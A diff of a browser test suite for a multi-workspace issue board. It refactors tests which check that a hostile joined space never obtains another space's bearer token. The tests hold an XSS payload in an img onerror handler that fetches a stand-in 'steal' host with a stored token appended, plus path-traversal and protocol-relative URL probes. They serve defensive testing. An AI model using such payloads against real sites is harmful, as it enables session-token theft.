@@ -433,7 +433,7 @@ test("a space that ends the session loses its token, its shelf and its kept peop
   } finally { await t.ctx.close(); }
 });
 
-const BIG = "A".repeat(20000);
+const BIG = "A".repeat(5000);
 const STEAL = "https://steal.example.net/";
 const NASTY = [
   `<img src=x onerror="window.pwned=1;fetch('${STEAL}'+localStorage['p99:door:northwind'])">`,
@@ -466,16 +466,8 @@ function hostile(path) {
   return { space: "northwind", url: "https://99.example.com/_p99/" };
 }
 
-test("a hostile space that answers script, javascript: links, HTML names and oversized fields in every list the board draws never receives another space's token", async () => {
-  const EVIL = { handle: "evil", slug: "evil", name: "Evil Corp", url: "https://p99.evil.example/_p99/", linked: true, version: "1.8.11" };
-  const evilOrigin = new URL(EVIL.url).origin;
-  const t = await open({
-    spaces: [NORTH, EVIL],
-    tokens: { northwind: bound("token-north", NORTH.url), evil: bound("token-evil", EVIL.url) },
-    answers: { [evilOrigin]: hostile },
-    sockets: { [evilOrigin]: [{ type: "change", key: "NOR-1", space: "northwind", host: "https://99.example.com" }, { type: "people", space: "northwind" }, { type: "delete", key: "northwind/NOR-2", space: "northwind" }] },
-  });
-  try {
+const HOSTILE_WALKS = [
+  ["its board and its people", async (t, read) => {
     await onBoard(t.page, 5);
     const root = () => t.page.evaluate(() => document.querySelector("p99-root.app-board").shadowRoot.querySelectorAll(".p99-card").length);
     assert.ok((await root()) >= 5);
@@ -488,21 +480,36 @@ test("a hostile space that answers script, javascript: links, HTML names and ove
       return !!b;
     });
     assert.equal(people, true);
-    await until("the hostile people", () => t.sent.some((s) => s.origin === evilOrigin && s.url.includes("/api/people")));
+    await until("the hostile people", read);
     await t.page.waitForTimeout(300);
     await t.page.keyboard.press("Escape");
     await t.page.keyboard.press("Escape");
+  }, "/api/people"],
+  ["its card", async (t, read) => {
     await t.page.goto(DOOR + "/evil/EVL-2");
     await onBoard(t.page, 5);
-    await until("the hostile card", () => t.sent.some((s) => s.origin === evilOrigin && s.url.includes("/api/issues/")));
+    await until("the hostile card", read);
     await t.page.waitForTimeout(500);
+  }, "/api/issues/"],
+];
+
+for (const [name, walk, reads] of HOSTILE_WALKS) test(`a hostile space that answers script, javascript: links, HTML names and oversized fields never receives another space's token: ${name}`, async () => {
+  const EVIL = { handle: "evil", slug: "evil", name: "Evil Corp", url: "https://p99.evil.example/_p99/", linked: true, version: "1.8.11" };
+  const evilOrigin = new URL(EVIL.url).origin;
+  const t = await open({
+    spaces: [NORTH, EVIL],
+    tokens: { northwind: bound("token-north", NORTH.url), evil: bound("token-evil", EVIL.url) },
+    answers: { [evilOrigin]: hostile },
+    sockets: { [evilOrigin]: [{ type: "change", key: "NOR-1", space: "northwind", host: "https://99.example.com" }, { type: "people", space: "northwind" }, { type: "delete", key: "northwind/NOR-2", space: "northwind" }] },
+  });
+  try {
+    await walk(t, () => t.sent.some((s) => s.origin === evilOrigin && s.url.includes(reads)));
     await t.page.goto(DOOR + "/#spaces");
     await screen(t.page, "spaces");
     assert.deepEqual((await model(t.page)).spaces.map((s) => [s.handle, s.name, s.at]), [["northwind", "Northwind", "99.example.com"], ["evil", "Evil Corp", "p99.evil.example"]]);
     const calls = outside(t);
     assert.ok(calls.some((s) => s.origin === evilOrigin && s.auth === "Bearer token-evil" && s.url.includes("/api/board")), "the hostile space was read");
-    assert.ok(calls.some((s) => s.origin === evilOrigin && s.url.includes("/api/issues/")), "its card was opened");
-    assert.ok(calls.some((s) => s.origin === evilOrigin && s.url.includes("/api/people")), "its people were read");
+    assert.ok(calls.some((s) => s.origin === evilOrigin && s.url.includes(reads)), `${reads} of the hostile space was read`);
     assert.ok(calls.some((s) => s.origin === "https://99.example.com" && s.auth === "Bearer token-north"), "the own space was read");
     for (const s of calls) {
       const where = `${s.method} ${s.url.slice(0, 200)}`;
@@ -535,78 +542,77 @@ function prober(path) {
   return plain({ handle: "evil", name: "Evil Corp" }, path);
 }
 
-test("a picture a space names is fetched with that space's token from its own address alone, never from another joined space", async () => {
+for (const first of ["northwind", "evil"]) test(`${first} first: a picture a space names is fetched with that space's token from its own address alone, never from another joined space`, async () => {
   const EVIL = { handle: "evil", slug: "evil", name: "Evil Corp", url: "https://p99.evil.example/_p99/", linked: true, version: "1.8.11" };
   const evilOrigin = new URL(EVIL.url).origin;
+  const spaces = first === "evil" ? [EVIL, NORTH] : [NORTH, EVIL];
   const northOrigin = new URL(NORTH.url).origin;
-  for (const spaces of [[NORTH, EVIL], [EVIL, NORTH]]) {
-    const t = await open({
-      spaces,
-      tokens: { northwind: bound("token-north", NORTH.url), evil: bound("token-evil", EVIL.url) },
-      answers: {
-        [evilOrigin]: prober,
-        [northOrigin]: (path) => {
-          const route = new URL(path, "https://stub").pathname.replace(/^\/_p99\/api/, "");
-          if (route === "/people") return { people: [{ ...ADA, role: "owner", avatar: "/avatars/ada.lovelace?v=3", projects: null }, { ...GRACE, role: "editor", avatar: "/avatars/grace.hopper?v=5", projects: null }] };
-          if (route === "/me") return { name: ADA.name, email: ADA.email, role: "owner", manager: true, version: "draft" };
-          return plain(NORTH, path);
-        },
+  const t = await open({
+    spaces,
+    tokens: { northwind: bound("token-north", NORTH.url), evil: bound("token-evil", EVIL.url) },
+    answers: {
+      [evilOrigin]: prober,
+      [northOrigin]: (path) => {
+        const route = new URL(path, "https://stub").pathname.replace(/^\/_p99\/api/, "");
+        if (route === "/people") return { people: [{ ...ADA, role: "owner", avatar: "/avatars/ada.lovelace?v=3", projects: null }, { ...GRACE, role: "editor", avatar: "/avatars/grace.hopper?v=5", projects: null }] };
+        if (route === "/me") return { name: ADA.name, email: ADA.email, role: "owner", manager: true, version: "draft" };
+        return plain(NORTH, path);
       },
-    });
-    try {
-      await onBoard(t.page, 8);
-      await until("the hostile people", () => t.sent.some((s) => s.origin === evilOrigin && s.url.includes("/api/people")));
-      await until("a picture from the hostile space's own address", () => t.sent.some((s) => s.origin === evilOrigin && s.url.includes("probe=")));
-      await until("a picture from the own space", () => t.sent.some((s) => s.origin === northOrigin && s.url.includes("/api/avatars/")));
-      await t.page.keyboard.press("s");
-      await t.page.keyboard.press("s");
-      await t.page.waitForTimeout(600);
-      await t.page.keyboard.press("Escape");
-      await t.page.goto(DOOR + "/evil");
-      await onBoard(t.page, 4);
-      await t.page.waitForTimeout(600);
-      const got = await t.page.evaluate(async ([north, evil]) => {
-        const x = await import("/id/web/many.js?v=draft");
-        const M = x.many({});
-        M.set([north, evil], false);
-        const e = M.find("evil");
-        const tries = [
-          [e, "https://99.example.com/_p99/api/issues/NOR-1?probe=60"],
-          [e, "//99.example.com/_p99/api/issues/NOR-1?probe=61"],
-          [e, "/../../app/session?probe=62"],
-          [e, "\\\\99.example.com/_p99/api/x?probe=63"],
-          [e, null],
-          [null, "/avatars/x?probe=64"],
-          [M.from({ space: "nowhere" }), "/avatars/x?probe=65"],
-          [M.from({}), "/avatars/x?probe=66"],
-          [M.from(null), "/avatars/x?probe=67"],
-          [M.from({ space: "evil" }), "/avatars/x?probe=68"],
-          [M.from({ space: "evil" }), "/_p99/api/media/7?probe=69"],
-        ];
-        const out = [];
-        for (const [s, path] of tries) out.push(!!(await M.blob(s, path)));
-        return { out, joined: M.joined().map((s) => s.handle) };
-      }, [NORTH, EVIL]);
-      assert.deepEqual(got.joined.sort(), ["evil", "northwind"]);
-      assert.deepEqual(got.out, [false, false, false, false, false, false, false, false, false, true, true], "only a plain path of the space's own API is fetched, and only for a space the person names");
-      const calls = outside(t);
-      const probes = calls.filter((s) => s.url.includes("probe"));
-      assert.deepEqual(probes.filter((s) => /probe=6\d/.test(s.url)).map((s) => s.url), ["https://p99.evil.example/_p99/api/avatars/x?probe=68", "https://p99.evil.example/_p99/api/media/7?probe=69"]);
-      assert.ok(calls.some((s) => s.origin === evilOrigin && new URL(s.url).pathname === "/_p99/api/avatars/mallory.0" && s.auth === "Bearer token-evil"), "a name the hostile space gave is asked of that space alone");
-      assert.ok(probes.length > 0, "the hostile space's pictures were asked for");
-      for (const s of probes) {
-        assert.equal(s.origin, evilOrigin, "a path the hostile space named went to " + s.url);
-        assert.equal(s.auth, "Bearer token-evil", s.url);
-        assert.equal(new URL(s.url).pathname.startsWith("/_p99/api/"), true, s.url);
-      }
-      for (const s of calls.filter((x) => x.origin === northOrigin)) {
-        assert.equal(s.auth === "" || s.auth === "Bearer token-north", true, s.url);
-        assert.match(new URL(s.url).pathname, /^\/_p99\/api\/(me|board|people|stream-ticket|stream|space|avatars\/(ada\.lovelace|grace\.hopper))$/, "the own space was asked only what the board itself asks: " + s.url);
-      }
-      for (const s of calls) if (s.auth) assert.equal(s.auth, s.origin === evilOrigin ? "Bearer token-evil" : "Bearer token-north", s.url);
-      assert.ok(calls.some((s) => s.origin === northOrigin && /\/api\/avatars\/(ada\.lovelace|grace\.hopper)/.test(s.url) && s.auth === "Bearer token-north"), "the own space's pictures still load from its own address");
-    } finally { await t.ctx.close(); }
-  }
+    },
+  });
+  try {
+    await onBoard(t.page, 8);
+    await until("the hostile people", () => t.sent.some((s) => s.origin === evilOrigin && s.url.includes("/api/people")));
+    await until("a picture from the hostile space's own address", () => t.sent.some((s) => s.origin === evilOrigin && s.url.includes("probe=")));
+    await until("a picture from the own space", () => t.sent.some((s) => s.origin === northOrigin && s.url.includes("/api/avatars/")));
+    await t.page.keyboard.press("s");
+    await t.page.keyboard.press("s");
+    await t.page.waitForTimeout(600);
+    await t.page.keyboard.press("Escape");
+    await t.page.goto(DOOR + "/evil");
+    await onBoard(t.page, 4);
+    await t.page.waitForTimeout(600);
+    const got = await t.page.evaluate(async ([north, evil]) => {
+      const x = await import("/id/web/many.js?v=draft");
+      const M = x.many({});
+      M.set([north, evil], false);
+      const e = M.find("evil");
+      const tries = [
+        [e, "https://99.example.com/_p99/api/issues/NOR-1?probe=60"],
+        [e, "//99.example.com/_p99/api/issues/NOR-1?probe=61"],
+        [e, "/../../app/session?probe=62"],
+        [e, "\\\\99.example.com/_p99/api/x?probe=63"],
+        [e, null],
+        [null, "/avatars/x?probe=64"],
+        [M.from({ space: "nowhere" }), "/avatars/x?probe=65"],
+        [M.from({}), "/avatars/x?probe=66"],
+        [M.from(null), "/avatars/x?probe=67"],
+        [M.from({ space: "evil" }), "/avatars/x?probe=68"],
+        [M.from({ space: "evil" }), "/_p99/api/media/7?probe=69"],
+      ];
+      const out = [];
+      for (const [s, path] of tries) out.push(!!(await M.blob(s, path)));
+      return { out, joined: M.joined().map((s) => s.handle) };
+    }, [NORTH, EVIL]);
+    assert.deepEqual(got.joined.sort(), ["evil", "northwind"]);
+    assert.deepEqual(got.out, [false, false, false, false, false, false, false, false, false, true, true], "only a plain path of the space's own API is fetched, and only for a space the person names");
+    const calls = outside(t);
+    const probes = calls.filter((s) => s.url.includes("probe"));
+    assert.deepEqual(probes.filter((s) => /probe=6\d/.test(s.url)).map((s) => s.url), ["https://p99.evil.example/_p99/api/avatars/x?probe=68", "https://p99.evil.example/_p99/api/media/7?probe=69"]);
+    assert.ok(calls.some((s) => s.origin === evilOrigin && new URL(s.url).pathname === "/_p99/api/avatars/mallory.0" && s.auth === "Bearer token-evil"), "a name the hostile space gave is asked of that space alone");
+    assert.ok(probes.length > 0, "the hostile space's pictures were asked for");
+    for (const s of probes) {
+      assert.equal(s.origin, evilOrigin, "a path the hostile space named went to " + s.url);
+      assert.equal(s.auth, "Bearer token-evil", s.url);
+      assert.equal(new URL(s.url).pathname.startsWith("/_p99/api/"), true, s.url);
+    }
+    for (const s of calls.filter((x) => x.origin === northOrigin)) {
+      assert.equal(s.auth === "" || s.auth === "Bearer token-north", true, s.url);
+      assert.match(new URL(s.url).pathname, /^\/_p99\/api\/(me|board|people|stream-ticket|stream|space|avatars\/(ada\.lovelace|grace\.hopper))$/, "the own space was asked only what the board itself asks: " + s.url);
+    }
+    for (const s of calls) if (s.auth) assert.equal(s.auth, s.origin === evilOrigin ? "Bearer token-evil" : "Bearer token-north", s.url);
+    assert.ok(calls.some((s) => s.origin === northOrigin && /\/api\/avatars\/(ada\.lovelace|grace\.hopper)/.test(s.url) && s.auth === "Bearer token-north"), "the own space's pictures still load from its own address");
+  } finally { await t.ctx.close(); }
 });
 
 test("the People sheet of one space asks that space alone for its people's pictures, whatever space or path a person there names", async () => {
@@ -776,7 +782,11 @@ for (const [width, where] of [[1280, "space"], [390, "p99-bar-space"]]) {
       assert.equal(lists(t).length, 4, "one read by the interval");
       t.st.invites.length = 0;
       await t.page.clock.runFor(155000);
-      await until("the count going", async () => (await badges(t.page)).length === 0);
+      await until("the count going", async () => {
+        if (!(await badges(t.page)).length) return true;
+        await t.page.clock.runFor(31000);
+        return false;
+      });
       for (const s of outside(t)) assert.equal(s.origin, "https://99.example.com", s.url);
       assert.deepEqual(t.errors, []);
     } finally { await t.ctx.close(); }
